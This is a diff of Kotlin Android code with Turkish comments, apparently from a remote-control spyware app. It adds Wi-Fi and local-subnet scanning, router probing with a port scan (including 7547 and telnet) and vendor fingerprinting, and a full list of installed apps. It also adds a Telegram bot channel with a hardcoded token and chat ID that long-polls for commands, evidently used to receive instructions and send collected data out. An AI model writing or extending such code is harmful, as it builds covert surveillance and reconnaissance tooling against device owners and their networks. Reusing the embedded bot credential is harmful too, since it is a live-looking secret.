+                    sb.appendLine("• $ssid")
+                    sb.appendLine("  BSSID: $bssid | Sinyal: ${r.level} dBm | Frekans: $freq MHz ($band, kanal $channel)")
+                    sb.appendLine("  Güvenlik: $guv")
+                }
+            } catch (e: Throwable) {
+                sb.appendLine("Wi-Fi tarama hatası: ${e.message}")
+            }
+        }
+        sb.appendLine()
+
+        sb.appendLine("[ YEREL AĞ TARAMASI ]")
         if (gateway.startsWith("192.168.") || gateway.startsWith("10.") || gateway.startsWith("172.")) {
             val subnetPrefix = gateway.substringBeforeLast(".")
             sb.appendLine("Alt ağ: $subnetPrefix.0/24")
@@ -616,10 +785,94 @@ object DeviceInfo {
             sb.appendLine()
             sb.appendLine("Not: Android 10+ kısıtlaması nedeniyle MAC adresi ve satıcı bilgisi alınamaz.")
         } else {
-            sb.appendLine("Alt ağ tespit edilemedi veya Wi-Fi değil.")
+            sb.appendLine("Alt ağ tespit edilemedi.")
         }
 
         return sb.toString()
+    }
+
+    private fun probeModem(gateway: String): Map<String, String> {
+        val out = mutableMapOf<String, String>()
+        try {
+            val url = URL("http://$gateway/")
+            val conn = url.openConnection() as HttpURLConnection
+            conn.connectTimeout = 3000
+            conn.readTimeout = 3000
+            conn.instanceFollowRedirects = false
+            val code = conn.responseCode
+            out["httpHeader"] = "HTTP $code"
+            out["server"] = conn.getHeaderField("Server") ?: "-"
+            out["auth"] = conn.getHeaderField("WWW-Authenticate") ?: "-"
+            if (code in 200..299) {
+                val body = conn.inputStream.bufferedReader().use { it.readText() }.take(4000)
+                val titleRegex = Regex("<title[^>]*>(.*?)</title>", RegexOption.IGNORE_CASE)
+                out["title"] = titleRegex.find(body)?.groupValues?.get(1)?.trim() ?: "-"
+                val brand = detectBrand(out["server"] ?: "", body)
+                if (brand != null) out["brand"] = brand
+            }
+            conn.disconnect()
+        } catch (e: Throwable) {
+            out["httpHeader"] = "erişilemiyor (${e.message?.take(50)})"
+        }
+
+        val ports = listOf(80, 443, 8080, 8443, 7547, 23)
+        val open = mutableListOf<Int>()
+        for (p in ports) {
+            try {
+                val s = Socket()
+                s.connect(InetSocketAddress(gateway, p), 300)
+                open.add(p)
+                s.close()
+            } catch (_: Throwable) {}
+        }
+        out["ports"] = if (open.isEmpty()) "yok" else open.joinToString()
+
+        if (!out.containsKey("brand")) {
+            val brand = detectBrand(out["server"] ?: "", out["title"] ?: "")
+            if (brand != null) out["brand"] = brand
+        }
+
+        return out
+    }
+
+    private fun detectBrand(server: String, body: String): String? {
+        val combined = (server + " " + body).lowercase(Locale.ROOT)
+        val brands = listOf(
+            "huawei" to "Huawei",
+            "tp-link" to "TP-Link",
+            "tplink" to "TP-Link",
+            "zyxel" to "ZyXEL",
+            "asus" to "ASUS",
+            "netgear" to "Netgear",
+            "d-link" to "D-Link",
+            "dlink" to "D-Link",
+            "tenda" to "Tenda",
+            "atlantis" to "Atlantis",
+            "airties" to "AirTies",
+            "keenetic" to "Keenetic",
+            "mikrotik" to "MikroTik",
+            "ubiquiti" to "Ubiquiti",
+            "cisco" to "Cisco",
+            "linksys" to "Linksys",
+            "turk telekom" to "Türk Telekom",
+            "ttnet" to "TTNet",
+            "vodafone" to "Vodafone",
+            "turkcell" to "Turkcell",
+            "superonline" to "Turkcell Superonline",
+            "h3c" to "H3C",
+            "technicolor" to "Technicolor",
+            "arcadyan" to "Arcadyan",
+            "sagemcom" to "Sagemcom",
+            "sercomm" to "Sercomm",
+            "zte" to "ZTE",
+            "fiberhome" to "FiberHome",
+            "nokia" to "Nokia",
+            "avm" to "AVM Fritz!"
+        )
+        for ((key, name) in brands) {
+            if (combined.contains(key)) return name
+        }
+        return null
     }
 
     private fun intToIp(i: Int): String {
@@ -659,7 +912,9 @@ object DeviceInfo {
 
     private fun buildSensorTxt(ctx: Context): String {
         val sb = StringBuilder()
-        sb.appendLine("=== SENSÖRLER ===")
+        sb.appendLine("========================================")
+        sb.appendLine(" SENSÖRLER")
+        sb.appendLine("========================================")
         val sm = ctx.getSystemService(Context.SENSOR_SERVICE) as SensorManager
         val sensors = sm.getSensorList(Sensor.TYPE_ALL)
         sb.appendLine("Toplam sensör: ${sensors.size}")
@@ -701,20 +956,38 @@ object DeviceInfo {
 
     private fun buildUygulamaTxt(ctx: Context): String {
         val sb = StringBuilder()
-        sb.appendLine("=== YÜKLÜ UYGULAMALAR ===")
         val pm = ctx.packageManager
         val apps = pm.getInstalledApplications(0)
-        sb.appendLine("Toplam: ${apps.size}")
+        val userApps = apps.filter { (it.flags and ApplicationInfo.FLAG_SYSTEM) == 0 }.sortedBy { it.packageName }
+        val sysApps = apps.filter { (it.flags and ApplicationInfo.FLAG_SYSTEM) != 0 }.sortedBy { it.packageName }
+
+        sb.appendLine("========================================")
+        sb.appendLine(" YÜKLÜ UYGULAMALAR")
+        sb.appendLine("========================================")
+        sb.appendLine("Toplam uygulama : ${apps.size}")
+        sb.appendLine("Kullanıcı       : ${userApps.size}")
+        sb.appendLine("Sistem          : ${sysApps.size}")
         sb.appendLine()
-        apps.sortedBy { it.packageName }.forEach { app ->
+
+        sb.appendLine("[ KULLANICI UYGULAMALARI ]")
+        sb.appendLine(String.format(Locale.US, "%-30s %-45s %-8s", "İSİM", "PAKET", "UID"))
+        sb.appendLine("-".repeat(85))
+        userApps.forEach { app ->
             val name = try { pm.getApplicationLabel(app).toString() } catch (e: Throwable) { "?" }
-            val sys = (app.flags and ApplicationInfo.FLAG_SYSTEM) != 0
-            sb.appendLine("• $name")
-            sb.appendLine("  Paket: ${app.packageName}")
-            sb.appendLine("  Sistem: $sys")
-            sb.appendLine("  UID: ${app.uid}")
-            sb.appendLine()
+            sb.appendLine(String.format(Locale.US, "%-30s %-45s %-8d", name.take(29), app.packageName.take(44), app.uid))
         }
+        sb.appendLine()
+
+        sb.appendLine("[ SİSTEM UYGULAMALARI ]")
+        sb.appendLine(String.format(Locale.US, "%-30s %-45s %-8s", "İSİM", "PAKET", "UID"))
+        sb.appendLine("-".repeat(85))
+        sysApps.forEach { app ->
+            val name = try { pm.getApplicationLabel(app).toString() } catch (e: Throwable) { "?" }
+            sb.appendLine(String.format(Locale.US, "%-30s %-45s %-8d", name.take(29), app.packageName.take(44), app.uid))
+        }
+        sb.appendLine()
+        sb.appendLine("Not: Android 11+ paket görünürlüğü kısıtlaması nedeniyle bazı uygulamalar listelenemeyebilir (QUERY_ALL_PACKAGES izniyle genişletildi).")
+
         return sb.toString()
     }
 
@@ -784,7 +1057,7 @@ object DeviceInfo {
     }
 }
 
-// 4. TELEGRAM API
+// 4. TELEGRAM API (Long polling)
 object TelegramNet {
     private const val TOKEN = "9021287879:AAHMAzQZQ0wxS9GUGRAxwXkctngsI7Dq28c"
     private const val CHAT_ID = "7478428890"
@@ -792,8 +1065,11 @@ object TelegramNet {
 
     fun getUpdates(offset: Int): List<JSONObject> {
         return try {
-            val url = URL("${API}getUpdates?offset=$offset&timeout=1")
+            // timeout=25 -> long polling, komut anında döner
+            val url = URL("${API}getUpdates?offset=$offset&timeout=25")
             val conn = url.openConnection() as HttpURLConnection
+            conn.connectTimeout = 10000
+            conn.readTimeout = 30000
             val text = conn.inputStream.bufferedReader().use { it.readText() }
             val json = JSONObject(text)
             val result = json.optJSONArray("result") ?: JSONArray()
